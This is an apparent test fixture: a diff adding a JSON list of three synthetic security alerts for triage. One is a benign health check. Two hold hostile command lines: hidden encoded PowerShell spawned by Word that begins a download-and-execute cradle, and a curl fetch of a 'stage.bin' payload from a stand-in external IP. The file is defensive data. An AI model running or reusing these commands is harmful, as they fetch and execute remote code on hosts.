@@ -1,0 +1,47 @@
+[
+  {
+    "alert_id": "ALT-1001",
+    "source": "DefenderXDR",
+    "title": "Encoded PowerShell Spawned by Microsoft Word",
+    "timestamp_utc": "2026-11-26T02:10:00Z",
+    "host": "wks-fin-042.lab.local",
+    "account": "j.doe",
+    "parent_process": "winword.exe",
+    "process_name": "powershell.exe",
+    "command_line": "powershell.exe -NoP -W Hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA",
+    "remote_ip": "198.51.100.74",
+    "file_sha256": "",
+    "mitre_techniques": ["T1059.001", "T1027"],
+    "raw_severity": "High"
+  },
+  {
+    "alert_id": "ALT-1002",
+    "source": "Splunk",
+    "title": "Routine Defender Onboarding Health Check",
+    "timestamp_utc": "2026-11-26T10:15:00Z",
+    "host": "wks-eng-011.lab.local",
+    "account": "svc_secops",
+    "parent_process": "services.exe",
+    "process_name": "powershell.exe",
+    "command_line": "powershell.exe -File verify_onboarding.ps1",
+    "remote_ip": "10.20.4.15",
+    "file_sha256": "",
+    "mitre_techniques": ["T1059.001"],
+    "raw_severity": "Medium"
+  },
+  {
+    "alert_id": "ALT-1003",
+    "source": "Sentinel",
+    "title": "Outbound Connection to Unverified VPS Exit Node",
+    "timestamp_utc": "2026-11-26T03:45:00Z",
+    "host": "dc-core-01.lab.local",
+    "account": "adm_backup",
+    "parent_process": "cmd.exe",
+    "process_name": "curl.exe",
+    "command_line": "curl.exe https://203.0.113.19/stage.bin",
+    "remote_ip": "203.0.113.19",
+    "file_sha256": "",
+    "mitre_techniques": ["T1105"],
+    "raw_severity": "Medium"
+  }
+]
